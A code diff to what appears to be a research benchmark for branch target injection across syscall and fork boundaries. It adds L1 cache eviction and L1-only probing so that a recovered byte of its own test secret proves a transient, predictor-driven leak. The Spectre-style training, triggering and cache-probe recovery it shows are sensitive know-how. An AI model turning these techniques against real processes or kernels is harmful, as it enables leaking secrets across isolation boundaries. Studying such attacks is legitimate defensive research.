@@ -14,6 +14,12 @@
  *
  * Multi-byte: the gadget leaks secret_str[leak_index]; the syscall arm walks
  * the secret string and recovers each byte from the probe argmax.
+ *
+ * Transient isolation: training architecturally executes the gadget, so after
+ * training probe[secret] is evicted from L1D with unrolled congruent loads (no
+ * branches, GHR preserved) and scoring is L1-only.  A leak after the boundary
+ * then proves predictor state survived AND drove a transient refill, rather
+ * than merely reflecting the architectural training touch.
  */
 #include "bench.h"
 
@@ -42,7 +48,7 @@ static void gadget_null(void) {
   (void)t;
 }
 __attribute__((noinline))
-static void benign(void) { asm volatile("nop"); }
+static void benign(void) { /* minimal architectural call target */ }
 
 static void *tgt_attack;
 static void *tgt_victim;
@@ -79,6 +85,8 @@ static void run_rounds(int kind, sc_score_t *atk, sc_score_t *nul,
       sc_hist_prime();
       al.b(&tgt_victim); /* populate victim BTB INDR entry */
       train_attacker();
+      sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                    * SC_PROBE_STRIDE], g);
       if (kind == 0)
         ctx_syscall();
       else {
@@ -89,7 +97,7 @@ static void run_rounds(int kind, sc_score_t *atk, sc_score_t *nul,
       al.b(&tgt_victim); /* trigger after the boundary */
       sc_fence();
       sc_score_t *s = arm ? nul : atk;
-      sc_probe_array(probe_array, g, s, 0x7777 + r + arm);
+      sc_probe_array_l1(probe_array, g, s, 0x7777 + r + arm);
       s->rounds++;
     }
   }
@@ -111,11 +119,13 @@ static int read_byte_syscall(int idx, const sc_geom_t *g, uint32_t tries,
     sc_hist_prime();
     al.b(&tgt_victim);
     train_attacker();
+    sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                  * SC_PROBE_STRIDE], g);
     ctx_syscall();
     sc_hist_prime();
     al.b(&tgt_victim);
     sc_fence();
-    sc_probe_array(probe_array, g, &atk, 0x51de + t);
+    sc_probe_array_l1(probe_array, g, &atk, 0x51de + t);
     atk.rounds++;
   }
   int best = sc_argmax(&atk);
@@ -146,11 +156,13 @@ static void run_fork(sc_score_t *atk, sc_score_t *nul, uint32_t R,
       }
       if (pid > 0)
         waitpid(pid, NULL, 0);
+      sc_evict_l1_line(&probe_array[(uintptr_t)(uint8_t)secret_str[leak_index]
+                                    * SC_PROBE_STRIDE], g);
       sc_hist_prime();
       al.b(&tgt_victim);
       sc_fence();
       sc_score_t *s = arm ? nul : atk;
-      sc_probe_array(probe_array, g, s, 0x8888 + r + arm);
+      sc_probe_array_l1(probe_array, g, s, 0x8888 + r + arm);
       s->rounds++;
     }
   }
@@ -193,7 +205,7 @@ int main(void) {
     sc_fence();
     gadget_secret();
     sc_fence();
-    sc_probe_array(probe_array, &g, &pos, 0x9999 + r);
+    sc_probe_array_l1(probe_array, &g, &pos, 0x9999 + r);
     pos.rounds++;
   }
   int pos_ok = pos.hits[expect] >= R / 2;
